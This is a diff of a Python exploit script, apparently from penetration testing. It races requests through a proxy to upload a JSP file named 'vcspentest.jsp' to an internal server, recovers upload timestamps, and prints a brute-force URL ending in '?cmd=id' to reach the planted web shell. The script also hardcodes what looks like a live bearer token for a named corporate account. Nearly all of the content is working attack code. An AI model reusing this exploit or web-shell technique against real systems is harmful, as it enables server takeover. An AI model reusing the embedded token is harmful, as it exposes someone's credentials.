@@ -51,7 +51,7 @@ PROXY = ("10.255.249.230", 8888)
 TARGET_HOST = "10.30.132.82"
 TARGET_PORT = 8081
 TOKEN = "eyJhbGciOiJFUzI1NiJ9.eyJzdWIiOiIxODEwOTQiLCJlbXBsb3llZUlkIjo0NzA1NDQsImVtcGxveWVlQ29kZSI6IjE4MTA5NCIsInVzZXJuYW1lIjoiMTgxMDk0IiwiaXN2aXAiOjEsInNzaWQiOiI0ZDc4NGYzNC0xMTE0LTQyNDQtODUxOS02ZGNhYTY5MzlhZWYiLCJkZXZpY2VMb2NhbFNlbmQiOiJNb3ppbGxhLzUuMCAoV2luZG93cyBOVCAxMC4wOyBXaW42NDsgeDY0OyBydjoxNTkuMCkgR2Vja28vMjAxMDAxMDEgRmlyZWZveC8xNTkuMEFORCIsImlhdCI6MTc5ODUxMDI2NiwiZXhwIjoxNzk4NTk2NjY2LCJpc3MiOiJ0dWFuZG41QHZpZXR0ZWwuY29tLnZuIn0.NytXGmoDskOjqYw4Xt_Xl4zl6-sabJxm22UVQ5i7AKy0j_WVdMoY9E2R2eJv9v-nTwhxQOsXLgKFDTGOb0JWHQ"
-FILEPATH = "470544/1798527414820_ef8b7995-aa79-40f2-895d-36fb77b59cff.jsp"
+FILEPATH = "<NEW_ATTACHMENT_PATH>"  # cap nhat sau upload file 500KB
 
 def connect_via_proxy():
     s = socket.socket()
@@ -103,25 +103,41 @@ def send_probe(name, order):
     resp = recv_all(s)
     s.close()
     results[name] = resp
-    print(f"\n=== {name} ({len(resp)} bytes) ===")
-    print(resp[-600:])
 
-def send_drop(name):
+def send_real(name):
     s = connect_via_proxy()
     req = make_request("vcspentest.jsp")
     barrier.wait()
     time.sleep(0.001)
     s.send(req)
+    s.shutdown(socket.SHUT_WR)  # dong chieu gui, server nhan FIN
+    # thu doc xem server tra gi
+    try:
+        s.settimeout(5)
+        resp = b""
+        while True:
+            chunk = s.recv(16384)
+            if not chunk:
+                break
+            resp += chunk
+        results[name] = f"Got {len(resp)} bytes:\n{resp.decode(errors='ignore')[:800]}"
+    except Exception as e:
+        results[name] = f"Error after shutdown: {e}"
     s.close()
-    results[name] = "DROPPED"
-    print(f"\n=== {name} ===\nDROPPED")
 
 t1 = threading.Thread(target=send_probe, args=("before", 1))
-t2 = threading.Thread(target=send_drop,  args=("real",))
+t2 = threading.Thread(target=send_real,  args=("real",))
 t3 = threading.Thread(target=send_probe, args=("after", 3))
 
 t1.start(); t2.start(); t3.start()
 t1.join();  t2.join();  t3.join()
+
+print("=== Before ===")
+print(results["before"][-600:])
+print("\n=== Real ===")
+print(results["real"])
+print("\n=== After ===")
+print(results["after"][-600:])
 
 all_resp = results.get("before","") + results.get("after","")
 timestamps = re.findall(r'ServiceMobile_V02/(\d{13})', all_resp)
@@ -132,9 +148,9 @@ if timestamps:
     print(f"[*] T_before = {ts[0]}")
     print(f"[*] T_after  = {ts[-1] if len(ts)>1 else '?'}")
     print(f"[*] Range: {t_max - t_min} ms")
-    print(f"[*] Brute: GET /ServiceMobile_V02/{{T}}vcspentest.jsp")
+    print(f"[*] Brute: GET /ServiceMobile_V02/{{T}}vcspentest.jsp?cmd=id")
     print(f"    T = {t_min}..{t_max}")
 else:
-    print("\n[!] Không tìm thấy timestamp!")
+    print("\n[!] Khong tim thay timestamp!")
     for name in ["before", "after"]:
         print(f"  [{name}] last 300: {results.get(name,'')[-300:]}")
